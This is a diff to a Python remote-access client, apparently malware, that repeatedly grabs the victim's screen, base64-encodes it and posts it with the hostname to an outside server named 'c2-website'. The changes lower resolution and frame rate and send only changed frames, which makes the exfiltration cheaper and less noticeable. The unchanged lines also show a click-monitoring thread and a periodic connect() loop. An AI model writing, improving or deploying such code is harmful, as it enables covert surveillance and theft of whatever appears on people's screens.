@@ -7,9 +7,10 @@ import platform
 import os
 import base64
 import io
-from PIL import ImageGrab
+from PIL import ImageGrab, Image
 import threading
 import subprocess
+import hashlib
 try:
     import pyautogui
 except Exception:
@@ -65,32 +66,42 @@ def get_system_info():
 def capture_screen():
     try:
         screenshot = ImageGrab.grab()
-        screenshot = screenshot.resize((1920, 1080))  # 1080p for highest quality
+        # Reduce resolution for better performance
+        screenshot = screenshot.resize((1280, 720), Image.LANCZOS)  # 720p instead of 1080p
         if screenshot.mode == 'RGBA':
             screenshot = screenshot.convert('RGB')
         buffer = io.BytesIO()
-        screenshot.save(buffer, format='JPEG', quality=95, optimize=True)
+        screenshot.save(buffer, format='JPEG', quality=80, optimize=True)  # Lower quality
         img_str = base64.b64encode(buffer.getvalue()).decode()
         return img_str
     except Exception as e:
         print("Screenshot error: {}".format(e))
         return None
 
+def get_screen_hash(img_data):
+    return hashlib.md5(img_data.encode()).hexdigest()
+
+last_screen_hash = None
+
 def send_screenshot():
-    frame_time = 1.0 / 30  # 30 FPS
+    global last_screen_hash
+    frame_time = 1.0 / 10  # Reduced to 10 FPS for better performance
     while True:
         start = time.time()
         try:
             screen_data = capture_screen()
             if screen_data:
-                name = socket.gethostname()
-                url = 'https://c2-website.vercel.app/screenshot'
-                data = {'name': name, 'screenshot': screen_data}
-                requests.post(url, json=data, timeout=2)
+                current_hash = get_screen_hash(screen_data)
+                if current_hash != last_screen_hash:  # Only send if screen changed
+                    last_screen_hash = current_hash
+                    name = socket.gethostname()
+                    url = 'https://c2-website.vercel.app/screenshot'
+                    data = {'name': name, 'screenshot': screen_data}
+                    requests.post(url, json=data, timeout=2)
         except Exception as e:
             print("Screenshot send error: {}".format(e))
         
-        # Maintain 30fps timing
+        # Maintain timing
         elapsed = time.time() - start
         sleep_time = max(0, frame_time - elapsed)
         time.sleep(sleep_time)
@@ -208,5 +219,5 @@ if __name__ == '__main__':
     click_thread = threading.Thread(target=check_clicks, daemon=True)
     click_thread.start()
     while True:
-        time.sleep(10)
+        time.sleep(60)  # Reduced from 10 to 60 seconds
         connect()
